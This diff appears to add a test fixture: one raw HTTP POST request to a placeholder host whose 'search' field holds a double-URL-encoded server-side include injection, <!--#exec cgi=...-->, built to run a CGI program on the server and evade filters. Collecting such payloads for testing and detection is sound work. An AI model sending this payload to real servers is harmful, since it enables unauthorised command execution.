@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 74
+Connection: close
+
+search=%253C%2521--%2523exec%2Bcgi%253D%2522%252Fcgi-bin%252Fx%2522--%253E
